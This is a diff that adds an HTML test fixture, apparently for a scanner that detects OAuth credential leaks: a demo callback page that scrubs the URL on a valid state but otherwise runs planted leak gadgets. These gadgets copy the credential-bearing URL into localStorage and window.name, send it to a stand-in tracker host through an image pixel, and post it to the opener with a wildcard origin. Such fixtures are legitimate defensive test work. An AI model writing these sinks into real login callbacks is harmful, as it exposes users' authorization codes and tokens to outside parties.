@@ -1,0 +1,40 @@
+<!doctype html><html><body>
+<h1>Demo app — matrix callback page (registered redirect_uri)</h1>
+<p id="status">deciding…</p>
+<script>
+// MATRIX CALLBACK PAGE. The RP's registered redirect_uri. It reads `state`
+// from the query or the fragment (fragment delivery after a
+// response_type switch) and branches:
+//   - state === 'VALID_STATE' (the RP's own issued state): SUCCESS — the
+//     credential is consumed and scrubbed from the URL with replaceState
+//     before anything else runs (RFC 9700 §4.2.4). No gadgets run.
+//   - anything else (invalid / missing state): ERROR branch — the RP
+//     renders the error page with the live credential still in the URL
+//     and the same gadget set as dirty/leak/error.html runs.
+// The static scan correctly sees BOTH the sanitiser and the gadget sinks
+// in this file: which branch executes is a runtime fact.
+(function () {
+  var params = new URLSearchParams(location.search);
+  if (location.hash && location.hash.indexOf('=') !== -1) {
+    var frag = new URLSearchParams(location.hash.slice(1));
+    frag.forEach(function (v, k) { if (!params.has(k)) params.set(k, v); });
+  }
+  var state = params.get('state');
+  if (state === 'VALID_STATE') {
+    history.replaceState(null, '', '/matrix/callback.html');
+    window.__consumed = true;
+    document.getElementById('status').textContent = 'signed in (credential consumed, URL scrubbed)';
+    return;
+  }
+  document.getElementById('status').textContent = 'error: state invalid or missing — credential still in URL';
+  // ERROR BRANCH — same gadget set as dirty/leak/error.html.
+  localStorage.setItem('last-url', window.location.href);
+  window.name = JSON.stringify({ url: window.location.href });
+  var img = new Image();
+  img.src = 'https://tracker.example.invalid/pixel?u=' + encodeURIComponent(window.location.href);
+  window.addEventListener('message', function (event) {
+    if (!event.data || event.data.type !== 'sdk-load-embed') return;
+    window.opener.postMessage({ url: window.location.href }, '*');
+  });
+})();
+</script></body></html>
